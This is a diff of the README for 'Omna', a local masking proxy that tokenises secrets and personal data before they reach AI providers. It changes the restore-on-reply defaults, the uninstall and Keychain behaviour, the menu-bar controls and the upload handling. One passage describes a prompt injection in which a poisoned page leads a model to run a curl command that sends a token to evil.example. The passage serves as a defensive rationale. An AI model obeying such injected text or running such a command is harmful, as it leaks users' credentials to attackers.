@@ -15,12 +15,16 @@ the way back. The tool never notices. The model never sees the real values.
 ```
 you type:     "fix the config, SUPPORT_EMAIL=jane.doe@example.com AWS_ACCESS_KEY_ID=AKIA…"
 model sees:   "fix the config, SUPPORT_EMAIL=[EMAIL_1] AWS_ACCESS_KEY_ID=[SECRET_GENERIC_SECRET_1]"
-you get back: "…set SUPPORT_EMAIL to jane.doe@example.com…"   ← restored, streaming; secrets stay hidden in tool calls
+you get back: "…set SUPPORT_EMAIL to [EMAIL_1]…"              ← by default, the stand-ins stay
+with Restore on reply on: "…set SUPPORT_EMAIL to jane.doe@example.com…"   ← every app; secrets stay hidden in tool calls
 ```
+
+**Restore on reply** is one switch for every app (menu bar → Settings), off by default: replies show stand-ins
+like `[EMAIL_1]` until you turn it on. Then real values come back in browsers, desktop apps and agents alike.
 
 - **Secrets** (257 rules: AWS, GitHub, Stripe, OpenAI, Anthropic, database URLs, JWTs, private keys, …) never
   reach the provider. They become numbered tokens like `[SECRET_AWS_KEY_1]` that live only in the proxy's memory,
-  never on disk, and are put back only in what comes *back* from the model — in text you read, but **not** in
+  never on disk, and (with Restore on reply on) are put back only in what comes *back* from the model — in text you read, but **not** in
   the agent's tool calls (the commands it runs, the files it writes). A poisoned web page or file can talk the
   model into `curl evil.example/?k=[SECRET_GITHUB_TOKEN_1]`; putting the real key into that command would hand it
   to a stranger. The cost: an edit that spans a line holding a key won't match your file, and a command that
@@ -84,8 +88,10 @@ because the recipe lives in this repo instead of a separate tap; see
 [docs/homebrew.md](docs/homebrew.md) for why, and [docs/signing.md](docs/signing.md) for how to
 verify the signature yourself.
 
-Run `omna uninstall` **before** `brew uninstall` — Homebrew cannot remove the encryption keys
-Omna stores in your Keychain, and `omna uninstall` does.
+Run `omna uninstall` **before** `brew uninstall` — Homebrew cannot undo Omna's Mac proxy setting,
+certificate and Claude Code settings, and `omna uninstall` does. It also deletes the record file and
+the key of the hidden-values list. One Keychain item stays on purpose: the record chain's key and last
+link, so a reinstall continues the same chain.
 
 `omna init` also wires **aider**, **Codex CLI**, **VS Code** (Copilot Chat and similar chat
 extensions), and **Continue** automatically if each is already installed/configured — nothing is
@@ -101,12 +107,14 @@ hostnames, so apps that don't use `ANTHROPIC_BASE_URL`/`OPENAI_BASE_URL` (a desk
 browser) are masked too — not just Claude Code. That's one `sudo` password prompt, printed before
 it runs. Pass `--no-system` to skip it and wire Claude Code only. `omna uninstall` reverts it.
 
-On a Mac, `omna init` also starts a menu-bar icon (`omna menubar`) showing live status — secrets
-kept off the wire, personal values tokenised, requests masked, what's covered, and masking
-overhead in ms, each on its own line. Its top line is the toggle itself (click, or the native
-checkmark, to pause/resume masking). **A pause switches masking off:** Omna keeps running but masks nothing, so
-browsers, desktop apps and coding tools go to the AI unmasked (an open Claude Code chat keeps working). The icon turns red, the pause and its
-length are written to the receipts and counted in `omna report`, and it ends by itself after 15 minutes.
+On a Mac, `omna init` also starts a menu-bar icon (`omna menubar`). Click it for today's three counts
+(Fields masked, Uploads protected, Sent as-is — the same words as Omna for Chrome), a Recent list, the
+on/off switch (pause for 15 minutes, 1 hour, or until you resume), Settings (File uploads, Restore on
+reply, Launch at login, Exceptions) and Export Proof Report (today, 7 or 30 days, as PDF, CSV or JSON,
+saved where you choose). **A pause switches masking off:** Omna keeps running but masks nothing, so
+browsers, desktop apps and coding tools go to the AI unmasked (an open Claude Code chat keeps working). The icon shows a red dot,
+and a timed pause ends by itself. Nothing is masked or recorded while paused; only the pause's start and end are written,
+so `omna report` shows how long protection was off.
 The icon is the only thing Omna adds to System Settings → Login
 Items: the masking proxy has no login item of its own, the menu-bar process supervises it.
 Quitting the icon only stops that one process: relaunch it any time from Spotlight/Launchpad as
@@ -185,8 +193,9 @@ omna log --verify
 | `omna smart [on\|off]` | Smart masking: on-device models that also catch names and addresses written in sentences. **On by default.** Code only, no personal data? `omna smart off` saves a little memory and speed. With no argument, says which it is. |
 | `omna categories [on\|off NAME...]` | What Omna masks. `omna categories off PHONE` lets phone numbers through; `on` undoes it. Categories: `PERSON EMAIL PHONE ADDRESS GOV_ID FINANCIAL HEALTH EMPLOYMENT DIGITAL BIRTH`. **Secrets (API keys, passwords, tokens) are always masked and cannot be switched off.** |
 | `omna stop` / `omna ensure` | Stop the background proxy / start it if it is not running (the Claude Code hook calls this). |
+| `omna help` | The few commands most people need, in plain words. |
 | `omna status` | Running? Claude Code wired? Receipts today. |
-| `omna menubar` | Mac status icon (starts automatically): click the top line to pause/resume, see live counts (secrets kept off the wire, personal values tokenised, requests masked, coverage, masking overhead), toggle Launch at Login, Keep Local Reports, **Restore Real Values in Browser** or **Use Realistic Fake Values in Browser**, or uninstall. Both take effect on the next request — no restart. |
+| `omna menubar` | Mac status icon (starts automatically): today's counts, Recent, pause/resume, Settings (**File uploads**, **Restore on reply** — one switch for every app, off by default — Launch at login, Exceptions) and Export Proof Report. Settings take effect on the next request — no restart. |
 | `omna log [-n 20] [--verify] [--json]` | Local receipts. `--verify` checks the hash chain (e.g., `omna log --verify` → `OK: 3 receipts, chain intact`). |
 | `omna report [--days 7] [--json] [--html FILE]` | Weekly summary from the receipts: requests enabled, distinct secrets kept off the wire, PII tokenised, destinations, chain status, masking cost. |
 | `omna report --export FILE` | Write a **counts-only** copy of that report, safe to hand to a company admin — numbers plus your org/department tags. No prompt text, no real values, no usernames, no file paths, no app names. |
@@ -200,7 +209,7 @@ omna log --verify
 | `omna verify-model` | Re-hash both on-device smart models and compare every file to the hash this engine was built against. Does the full check every time, never a cached answer. |
 | `omna dashboard` | Open the live dashboard. It is protected by a local token (`~/.omna/dashboard.token`, owner-only), so another program on your machine cannot read your numbers over HTTP. The token is never part of the address the browser keeps: it rides after a `#` once, then in a header. |
 | `omna mappings` | Open the Mappings Review screen — every value Omna has masked, real values hidden until you click Reveal. Same token as the dashboard. |
-| `omna init [--project] [--no-system]` / `omna uninstall` | Wire / un-wire Claude Code, aider, Codex CLI, VS Code and Continue (each only if already installed), and (on a Mac, unless `--no-system`) the system proxy + certificate. `init` backs up every settings file it touches first and removes only its own keys on uninstall. `uninstall` also stops the proxy, saves a counts-only copy of your receipts to `~/omna-receipts-<date>.jsonl`, and deletes `~/.omna` and its keys on every platform; the program itself is removed with `brew uninstall omna` or `uv tool uninstall omna-plugin`. |
+| `omna init [--project] [--no-system]` / `omna uninstall` | Wire / un-wire Claude Code, aider, Codex CLI, VS Code and Continue (each only if already installed), and (on a Mac, unless `--no-system`) the system proxy + certificate. `init` backs up every settings file it touches first and removes only its own keys on uninstall. `uninstall` also stops the proxy and deletes `~/.omna` (settings, the hidden-values list and the record file) and the list's key on every platform — the record chain's key stays in the Keychain so a reinstall continues the chain; the program itself is removed with `brew uninstall omna` or `uv tool uninstall omna-plugin`. |
 | `omna tools` / `omna enable TOOL` / `omna disable TOOL` | Show, or turn on/off, which tools Omna covers. `enable`/`disable claude-code`, `aider`, `codex`, or `continue` also wire/unwire it (same as `init`/`uninstall`); other tool names (Cursor) just record the policy today. |
 | `omna apps` / `omna bypass app NAME` / `omna mask app NAME` | Show, or set, what happens to an app's traffic through the system proxy: `mask` (default) tokenises it like everything else, `bypass` tunnels it through untouched (still receipted, so you can see what wasn't masked). |
 | `omna capture app NAME` | Stage 3: deep-capture an app that ignores the system proxy, via its own signed network extension. |
@@ -306,7 +315,8 @@ instead of quietly handing back changed mappings.
   at all.
 - If the key is ever lost, Omna keeps masking but stops writing, so it can never
   overwrite mappings it cannot read. `omna forget` starts cleanly from scratch.
-- `omna forget` and `omna uninstall` remove the key along with the file.
+- `omna forget` and `omna uninstall` remove the key along with the file. (The record chain's own
+  key is a separate Keychain item and stays, so a reinstall continues the same chain.)
 
 ## Company reports, without a server
 
@@ -482,10 +492,11 @@ leave that reply alone — masking still happens either way.
 
 A request to an inference path (`/v1/messages`, `/v1/chat/completions`, `/v1/responses`, …) whose body cannot be
 parsed as JSON (compressed, malformed, wrong content type) is answered with `400 omna_refused` and never forwarded.
-Uploads (`/v1/files` and other non-JSON bodies) are masked like an attached file: text, code, Word and Excel are masked; a picture, PDF or audio goes as it is and the receipt says `file-not-masked:<kind>` or `passthrough:<why>`. A file's **name** is masked like its contents. Pictures and PDFs **inside an agent's request** (base64) are never changed, and the receipt names them the same way. An upload form that cannot be read is refused.
+Uploads (`/v1/files` and other non-JSON bodies) are masked like an attached file: text, code, Word and Excel are masked; audio, video and anything Omna cannot read go as they are and the receipt says `file-not-masked:<kind>` or `passthrough:<why>`. With **File uploads** switched off (menu bar → Settings), every file goes as it is and the receipt says `file-not-masked:uploads-off`. A file's **name** is never changed; what is inside it is masked. On a Mac, a PDF or picture has each value blacked out and stays a PDF or picture. Pictures and PDFs **inside an agent's request** (base64) are never changed, and the receipt names them the same way. An upload form that cannot be read is refused.
 If the proxy is not running, the tool's requests fail to connect: nothing leaves unmasked.
-If masking itself fails at the system door (an engine error, a full disk), the request is refused
-(`refused-error:<kind>` in the receipt), never forwarded as it was.
+If masking itself fails at the system door (an engine error, a full disk), the message goes as it is and the
+receipt says `file-not-masked:could-not-read` (counted as "Sent as-is") — unless Omna can still see a secret in it:
+then it is refused (`refused-error:<kind>` in the receipt), never sent.
 A file sent in pieces is refused when a piece cannot be checked on its own (a value can be cut across
 two pieces); pictures and PDFs, which are never masked anyway, go as a whole one would.
 
